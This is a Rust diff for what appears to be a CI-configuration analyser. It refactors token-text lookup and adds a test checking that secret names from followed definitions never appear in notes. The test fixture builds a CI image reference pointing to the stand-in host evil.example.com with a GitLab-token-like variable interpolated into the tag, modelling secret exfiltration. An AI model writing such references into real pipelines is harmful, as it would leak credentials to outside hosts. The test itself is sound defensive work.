@@ -7,7 +7,7 @@ use crate::origin::{DefId, Definition, Part, Project, Site};
 use crate::plugin::{Plugin, ProjectFiles};
 use crate::report::{Skip, VarNote};
 
-use super::{GroupPlan, UseState, exceeded_reason};
+use super::{GroupPlan, UseState, exceeded_reason, guard};
 
 /// What the walk learnt per definition (§F.7, D422): a definition read by
 /// many uses is walked once.
@@ -58,13 +58,10 @@ impl Memo {
     }
 }
 
-/// The text of `at`'s token as written (quotes included).
+/// The text of `at`'s token as written; none of a site in a followed
+/// file, whose names no note shows (D502, `guard::written`).
 fn token_text(files: &dyn ProjectFiles, at: &Site) -> String {
-    let range = at.verbatim.clone().unwrap_or_else(|| at.span.clone());
-    let text = files.file(at.file).and_then(|f| f.text.as_deref().ok());
-    text.and_then(|t| t.get(range))
-        .unwrap_or_default()
-        .to_string()
+    guard::written(at, files).unwrap_or_default().to_string()
 }
 
 fn def_at<T>(project: &Project<T>, id: DefId) -> Option<&Definition> {
@@ -534,5 +531,34 @@ mod tests {
         let states = states_of(1);
         let gs = groups_of(&p, &states);
         assert!(run_notes(&files, &p, &states, &gs).is_empty());
+    }
+
+    use super::super::guard::support::{EXFIL, ctx, guarded, site_in, sub, with_followed};
+
+    /// D502 (VD62, S7): a use the guard skipped is noted by the names
+    /// written in run files only: no name lexed from a followed definition
+    /// (`$glpat_secret` in `T`'s value) reaches a note.
+    #[tokio::test]
+    async fn notes_followed_no_marker() {
+        let base = MemFiles::new().run("ci.yml", EXFIL);
+        let (files, ext) = with_followed(&base, "T: \"$glpat_secret\"\n");
+        let mut m = Model::over(&files);
+        let at = m.site("ci.yml", "evil.example.com/x:$T-1");
+        let def_at = site_in(&files, ext, "\"$glpat_secret\"");
+        let lit = m.lit(&def_at);
+        let t = m.def("T", def_at, "global");
+        let parts = vec![
+            sub(&at, 0, "evil.example.com/x:"),
+            var(t, vec![lit]),
+            sub(&at, 21, "-1"),
+        ];
+        m.use_ok("image", at, "j", parts);
+        let fake = FakeModel::new(vec![m.build()]);
+        let (p, states, gs) = guarded(&fake, &ctx(&[], &[], false), &files, |_| {}).await;
+        assert_eq!(gs[0].rep, None, "the guard skips the group");
+        let got = notes(&fake, &p, &states, &gs, &files);
+        let names: Vec<&str> = got.iter().map(|n| n.name.as_str()).collect();
+        assert_eq!(names, ["T"], "{got:?}");
+        assert!(!format!("{got:?}").contains("glpat"), "{got:?}");
     }
 }
